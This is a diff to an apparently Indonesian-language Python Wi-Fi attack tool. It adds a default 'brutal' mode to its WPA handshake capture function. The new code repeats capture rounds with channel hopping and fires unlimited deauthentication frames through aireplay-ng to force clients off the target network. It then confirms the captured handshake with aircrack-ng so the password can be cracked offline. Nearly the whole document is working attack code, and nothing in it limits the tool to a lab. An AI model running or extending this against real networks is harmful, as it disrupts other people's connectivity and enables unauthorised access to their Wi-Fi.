@@ -9,6 +9,7 @@ Backends: airodump-ng (preferred) or scapy EAPOL sniffing.
 
 import glob
 import os
+import re
 import shutil
 import subprocess
 import time
@@ -21,9 +22,17 @@ from .scanner import Network
 def capture_handshake(target: Network, interface: str = "wlan0",
                       duration: int = 60, output_dir: str = "captures",
                       method: str = "auto", deauth: bool = True,
-                      deauth_duration: int = 10) -> dict:
+                      deauth_duration: int = 10, brutal: bool = True,
+                      rounds: int = 0) -> dict:
     """
     Capture the WPA 4-way handshake for a target network.
+
+    Mode brutal (default) menjalankan beberapa ronde capture:
+      ronde 1   - airodump-ng terkunci di kanal hasil scan;
+      ronde 2+  - airodump-ng hopping semua kanal (kanal scan bisa salah
+                  atau AP di luar jangkauan adapter).
+    Setiap ronde menembakkan deauth terus-menerus untuk memaksa klien
+    re-auth, dan capture berhenti lebih awal begitu handshake terdeteksi.
 
     Steps:
       1. (Optional) send deauth frames to force a client to re-authenticate.
@@ -33,16 +42,22 @@ def capture_handshake(target: Network, interface: str = "wlan0",
     Args:
         target:          target Network
         interface:       wireless interface (monitor mode)
-        duration:        max capture time in seconds
+        duration:        max capture time per ronde in seconds
         output_dir:      directory to save captures
         method:          'airodump', 'scapy', or 'auto'
         deauth:          send deauth frames to force re-auth
         deauth_duration: how long to run the deauth attack
+        brutal:          aktifkan multi-ronde + fallback hopping kanal
+        rounds:          jumlah ronde (0 = otomatis: 3 bila brutal, selain itu 1)
 
     Returns:
         dict with capture status, file paths, and handshake completeness.
     """
-    utils.log(f"Menangkap handshake untuk {target.ssid} ({target.bssid})", "attack", "HANDSHAKE")
+    if rounds <= 0:
+        rounds = 3 if brutal else 1
+    utils.log(f"Menangkap handshake untuk {target.ssid} ({target.bssid})"
+              + (f" · mode brutal: sampai {rounds} percobaan" if rounds > 1 else ""),
+              "attack", "HANDSHAKE")
     utils.ensure_dir(output_dir)
 
     method = _resolve_method(method, "airodump-ng", "scapy")
@@ -55,11 +70,25 @@ def capture_handshake(target: Network, interface: str = "wlan0",
             "capture_file": "", "handshake_captured": False,
             "error": "butuh akses root — jalankan dengan sudo",
         }
-    prefix = _capture_prefix(output_dir, target)
 
-    if method == "airodump":
-        return _capture_airodump(target, interface, duration, prefix, deauth, deauth_duration)
-    return _capture_scapy(target, interface, duration, prefix, deauth, deauth_duration)
+    last: dict = {}
+    for attempt in range(1, rounds + 1):
+        prefix = _capture_prefix(output_dir, target)
+        hop = bool(brutal and attempt > 1)
+        if method == "airodump":
+            last = _capture_airodump(target, interface, duration, prefix, deauth,
+                                     deauth_duration, hop_channels=hop)
+        else:
+            last = _capture_scapy(target, interface, duration, prefix, deauth,
+                                  deauth_duration)
+        last["attempts"] = attempt
+        if last.get("handshake_captured"):
+            return last
+        if attempt < rounds:
+            utils.log(f"Percobaan {attempt}/{rounds} belum menghasilkan handshake; "
+                      f"melanjut ke percobaan berikutnya...", "warn", "HANDSHAKE")
+    last["attempts"] = rounds
+    return last
 
 
 def _capture_prefix(output_dir: str, target: Network) -> str:
@@ -132,7 +161,7 @@ def _restore_managed_mode(interface: str) -> bool:
 
 
 def _capture_airodump(target: Network, interface: str, duration: int, prefix: str,
-                      deauth: bool, deauth_dur: int) -> dict:
+                      deauth: bool, deauth_dur: int, hop_channels: bool = False) -> dict:
     airodump = utils.find_tool("airodump-ng")
     if not airodump:
         utils.log("airodump-ng tidak ditemukan; pakai tangkapan scapy.", "warn", "HANDSHAKE")
@@ -152,10 +181,11 @@ def _capture_airodump(target: Network, interface: str, duration: int, prefix: st
 
     deauth_proc = None
     try:
-        # 1. Deauth to force reconnection (run in background)
+        # 1. Deauth terus-menerus selama capture demi memaksa re-authentication
         aireplay = utils.find_tool("aireplay-ng")
         if deauth and aireplay:
-            utils.log(f"Mengirim frame deauth selama {deauth_dur}s untuk memaksa re-auth...", "attack", "HANDSHAKE")
+            utils.log("Mengirim frame deauth terus-menerus selama capture "
+                      "untuk memaksa klien re-auth...", "attack", "HANDSHAKE")
             deauth_proc = subprocess.Popen(
                 [aireplay, "--deauth", "0", "-a", target.bssid, "-D", interface],
                 stdout=subprocess.PIPE, stderr=subprocess.STDOUT, text=True
@@ -163,13 +193,26 @@ def _capture_airodump(target: Network, interface: str, duration: int, prefix: st
         elif deauth:
             utils.log("aireplay-ng tidak ditemukan; lanjut capture tanpa deauth.", "warn", "HANDSHAKE")
 
-        # 2. Capture
-        cmd = [airodump, "--bssid", target.bssid, "-w", prefix,
-               "-c", str(target.channel or 6), interface]
+        # 2. Capture — brutal: berhenti lebih awal begitu handshake terdeteksi
+        cmd = [airodump, "--bssid", target.bssid, "-w", prefix, interface]
+        if hop_channels:
+            utils.log("Channel hopping: airodump menyapu semua kanal "
+                      "(kanal hasil scan mungkin salah).", "info", "HANDSHAKE")
+        else:
+            cmd += ["-c", str(target.channel or 6)]
         utils.log(f"Menangkap: {' '.join(cmd)}", "info", "HANDSHAKE")
         try:
             cap_proc = subprocess.Popen(cmd, stdout=subprocess.PIPE, stderr=subprocess.STDOUT, text=True)
-            time.sleep(duration)
+            elapsed = 0
+            while elapsed < duration:
+                step = min(8, duration - elapsed)
+                time.sleep(step)
+                elapsed += step
+                cap = _find_capture_file(prefix)
+                if os.path.exists(cap) and _verify_handshake_file(cap):
+                    utils.log("Handshake sudah tertangkap — tangkapan dihentikan lebih awal.",
+                              "ok", "HANDSHAKE")
+                    break
             cap_proc.terminate()
             try:
                 cap_out = cap_proc.communicate(timeout=5)[0] or ""
@@ -203,8 +246,16 @@ def _capture_airodump(target: Network, interface: str, duration: int, prefix: st
     # 3. Verify handshake (airodump menulis prefix-01.cap)
     cap_file = _find_capture_file(prefix)
     has_handshake = _verify_handshake_file(cap_file)
-    utils.log(f"Handshake {'tertangkap' if has_handshake else 'TIDAK tertangkap'} -> {cap_file}",
-              "ok" if has_handshake else "warn", "HANDSHAKE")
+    beacons = _ap_beacon_count(prefix, target.bssid)
+    if has_handshake:
+        utils.log(f"Handshake TERTANGKAP -> {cap_file}", "ok", "HANDSHAKE")
+    elif beacons == 0:
+        utils.log(f"Handshake TIDAK tertangkap — AP '{target.ssid}' tidak terdengar sama sekali "
+                  f"(0 beacon di kanal {target.channel}). Kemungkinan kanal hasil scan salah "
+                  f"atau AP di luar jangkauan adapter. File: {cap_file}", "warn", "HANDSHAKE")
+    else:
+        utils.log(f"Handshake TIDAK tertangkap -> {cap_file} "
+                  f"({beacons} beacon AP terlihat, belum ada re-auth klien)", "warn", "HANDSHAKE")
 
     return {
         "tool": "airodump-ng",
@@ -214,6 +265,8 @@ def _capture_airodump(target: Network, interface: str, duration: int, prefix: st
         "capture_file": cap_file,
         "handshake_captured": has_handshake,
         "deauth_used": deauth,
+        "hop_channels": hop_channels,
+        "ap_beacons_seen": beacons,
     }
 
 
@@ -314,8 +367,15 @@ def _verify_handshake_file(cap_file: str) -> bool:
     # Use aircrack-ng to check, or just check file size heuristic
     if utils.find_tool("aircrack-ng"):
         try:
-            out = subprocess.run(["aircrack-ng", cap_file], capture_output=True, text=True, timeout=10)
-            return "1 handshake" in out.stdout
+            out = subprocess.run(["aircrack-ng", cap_file], capture_output=True,
+                                 text=True, timeout=15).stdout or ""
+            # airodump/aircrack menulis "WPA (1 handshake)" / "WPA (2 handshakes)"
+            m = re.search(r"(\d+)\s+handshake", out)
+            if m:
+                return int(m.group(1)) >= 1
+            # aircrack jalan & tabel jaringan tercetak, tapi tanpa handshake
+            if "potential target" in out or re.search(r"\b[0-9A-Fa-f]{2}(:[0-9A-Fa-f]{2}){5}\b", out):
+                return False
         except Exception:
             pass
     # Heuristic: a .cap with a handshake is typically > 1KB
@@ -323,6 +383,33 @@ def _verify_handshake_file(cap_file: str) -> bool:
         return os.path.getsize(cap_file) > 1024
     except OSError:
         return False
+
+
+def _ap_beacon_count(prefix: str, bssid: str):
+    """Jumlah beacon yang terlihat untuk AP target dari CSV airodump.
+
+    Mengembalikan integer (0 = AP tidak terdengar sama sekali) atau None
+    bila data tidak tersedia.
+    """
+    path = f"{prefix}-01.csv"
+    if not os.path.exists(path):
+        cands = [c for c in glob.glob(f"{prefix}*.csv")
+                 if "kismet" not in c and "log" not in c]
+        path = cands[0] if cands else ""
+    if not path:
+        return None
+    try:
+        with open(path, encoding="utf-8", errors="replace") as f:
+            for row in f:
+                parts = [p.strip() for p in row.split(",")]
+                if len(parts) > 9 and parts[0].upper() == (bssid or "").upper():
+                    try:
+                        return int(parts[9])  # kolom "# beacons"
+                    except ValueError:
+                        return None
+    except OSError:
+        return None
+    return None
 
 
 def _resolve_method(requested: str, preferred: str, fallback: str) -> str:
